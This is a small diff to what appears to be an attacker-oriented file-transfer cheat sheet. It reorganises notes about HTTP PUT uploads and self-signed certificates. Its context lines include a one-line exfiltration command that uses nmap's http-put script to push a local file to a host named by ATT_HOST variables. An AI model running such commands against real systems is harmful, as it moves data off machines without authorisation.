@@ -253,7 +253,9 @@ export LFILE=testfile_200MB; cat $PWD/${LFILE}.b64 | base64 -d > $PWD/$LFILE; rm
 
 TESTED ON: Kali 2023.2
 
-**NOTE**: uses `HTTP PUT`
+**NOTES**:
+* uses `HTTP PUT`
+* works with self-signed X.509 certificates
 
 ### (HTTP)
 
@@ -308,8 +310,6 @@ export LFILE=testfile_200MB;
 ```
 echo "[*] LOCAL MD5 (CLIENT): $(md5sum $PWD/$LFILE | cut -d ' ' -f1)"; nmap -p $ATT_PORT $ATT_HOST --script http-put --script-args http-put.url="$ATT_PATH$LFILE",http-put.file="$LFILE";
 ```
-
-**NOTE**: works with self-signed X.509 certificates
 
 ## `openssl` (HTTPS)
 
